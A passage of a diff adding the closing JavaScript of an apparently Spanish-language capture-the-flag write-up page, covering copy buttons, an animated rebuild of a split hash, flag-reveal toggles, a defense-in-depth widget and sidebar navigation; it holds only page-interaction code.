+        btn.textContent = 'copiado';
+        btn.dataset.done = '1';
+      } catch {
+        btn.textContent = 'selecciona y copia';
+      }
+      setTimeout(()=>{ btn.textContent = 'copiar'; delete btn.dataset.done; }, 1900);
+    });
+  });
+
+  /* ── Reconstrucción del hash troceado ────────────────────────── */
+  const rebuild = document.getElementById('rebuildBtn');
+  const out = document.getElementById('hashOut');
+  const frags = [...document.querySelectorAll('#treeBox .frag')];
+  if (rebuild){
+    rebuild.addEventListener('click', ()=>{
+      frags.forEach(f=>f.classList.remove('lit'));
+      out.innerHTML = '<span class="ph">uniendo fragmentos…</span>';
+      const pieces = frags.map(f=>f.textContent);
+      const delay = reduce ? 0 : 520;
+      pieces.forEach((p,i)=>{
+        setTimeout(()=>{
+          frags[i].classList.add('lit');
+          out.textContent = pieces.slice(0, i+1).join('/');
+          if (i === pieces.length - 1){
+            setTimeout(()=>{
+              out.innerHTML = pieces.join('/') +
+                '<br><br><span class="ph">Un <code>/</code> insertado por cada nivel de profundidad. ' +
+                'El hash de suedoe no contenía ninguno, así que salió íntegro en una línea.</span>';
+            }, delay ? 420 : 0);
+          }
+        }, delay * i);
+      });
+    });
+  }
+
+  /* ── Flags selladas ──────────────────────────────────────────── */
+  document.querySelectorAll('.flagval').forEach(btn=>{
+    btn.addEventListener('click', ()=>{
+      const txt = btn.querySelector('.txt');
+      if (btn.dataset.open === '1'){
+        btn.dataset.open = '0';
+        txt.textContent = btn.dataset.label || 'Mostrar la flag';
+      } else {
+        btn.dataset.label = txt.textContent;
+        btn.dataset.open = '1';
+        txt.textContent = btn.dataset.flag;
+      }
+    });
+  });
+
+  /* ── Defensa en profundidad: romper un eslabón ───────────────── */
+  const verdict = document.getElementById('ddVerdict');
+  const baseVerdict = verdict ? verdict.innerHTML : '';
+  document.querySelectorAll('#ddRow .ddl').forEach(btn=>{
+    btn.addEventListener('click', ()=>{
+      const was = btn.dataset.broken === '1';
+      document.querySelectorAll('#ddRow .ddl').forEach(b=>b.dataset.broken = '0');
+      if (was){
+        verdict.innerHTML = baseVerdict;
+        verdict.classList.remove('cut');
+      } else {
+        btn.dataset.broken = '1';
+        verdict.textContent = btn.dataset.cut;
+        verdict.classList.add('cut');
+      }
+    });
+  });
+
+  /* ── Índice lateral activo ───────────────────────────────────── */
+  const navLinks = [...document.querySelectorAll('#docknav a')];
+  const secs = navLinks.map(a=>document.querySelector(a.getAttribute('href'))).filter(Boolean);
+  const navIO = new IntersectionObserver((entries)=>{
+    entries.forEach(e=>{
+      if (!e.isIntersecting) return;
+      navLinks.forEach(a=>a.removeAttribute('aria-current'));
+      const a = navLinks.find(x=>x.getAttribute('href') === '#' + e.target.id);
+      if (a) a.setAttribute('aria-current','true');
+    });
+  },{rootMargin:'-45% 0px -50% 0px'});
+  secs.forEach(s=>navIO.observe(s));
+})();
+</script>
+</body>
+</html>
